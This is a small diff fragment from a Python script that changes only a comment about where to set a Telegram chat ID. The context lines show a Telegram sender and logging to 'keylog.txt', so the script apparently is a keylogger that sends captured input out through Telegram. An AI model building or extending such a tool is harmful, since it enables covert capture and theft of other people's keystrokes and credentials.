@@ -13,7 +13,7 @@ if not os.path.exists(log_dir):
     os.makedirs(log_dir)
     
 # initialize Telegram sender
-bot = telegram.SendToTelegram(chat_id=os.getenv("CHAT_ID"))  # ganti dengan chat ID kamu
+bot = telegram.SendToTelegram(chat_id=os.getenv("CHAT_ID"))  # set chatid at .env
 
 logging.basicConfig(
     filename=os.path.join(log_dir, "keylog.txt"),
